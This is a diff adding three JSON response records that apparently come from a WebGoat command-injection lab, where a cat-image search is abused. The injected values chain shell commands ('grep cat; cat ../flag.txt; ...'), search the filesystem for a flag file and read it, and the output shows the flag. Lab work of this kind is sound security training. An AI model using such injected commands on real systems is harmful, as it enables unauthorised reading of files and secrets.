@@ -1,0 +1,22 @@
+{
+  "command" : "grep cat; cat ../flag.txt; echo images/*.txt",
+  "console" : "Command: grep cat; cat ../flag.txt; echo images/*.txt\ncat: ../flag.txt: No such file or directory\nimages/luna.txt images/milo.txt images/nala.txt images/pixel.txt images/tiger.txt\n",
+  "stdout" : "cat: ../flag.txt: No such file or directory\nimages/luna.txt images/milo.txt images/nala.txt images/pixel.txt images/tiger.txt\n",
+  "timedOut" : false,
+  "executionError" : null,
+  "cats" : [ ]
+}{
+  "command" : "grep cat; find / -maxdepth 6 -iname \"flag.txt\" 2>/dev/null; echo images/*.txt",
+  "console" : "Command: grep cat; find / -maxdepth 6 -iname \"flag.txt\" 2>/dev/null; echo images/*.txt\n/home/webgoat/.webgoat-2026.6-SNAPSHOT/command-injection/auditor1/flag.txt\nimages/luna.txt images/milo.txt images/nala.txt images/pixel.txt images/tiger.txt\n",
+  "stdout" : "/home/webgoat/.webgoat-2026.6-SNAPSHOT/command-injection/auditor1/flag.txt\nimages/luna.txt images/milo.txt images/nala.txt images/pixel.txt images/tiger.txt\n",
+  "timedOut" : false,
+  "executionError" : null,
+  "cats" : [ ]
+}{
+  "command" : "grep cat; cat /home/webgoat/.webgoat-2026.6-SNAPSHOT/command-injection/auditor1/flag.txt; echo images/*.txt",
+  "console" : "Command: grep cat; cat /home/webgoat/.webgoat-2026.6-SNAPSHOT/command-injection/auditor1/flag.txt; echo images/*.txt\nflag{4d522397-df91-49fc-939e-5afcf81acd16}images/luna.txt images/milo.txt images/nala.txt images/pixel.txt images/tiger.txt\n",
+  "stdout" : "flag{4d522397-df91-49fc-939e-5afcf81acd16}images/luna.txt images/milo.txt images/nala.txt images/pixel.txt images/tiger.txt\n",
+  "timedOut" : false,
+  "executionError" : null,
+  "cats" : [ ]
+}
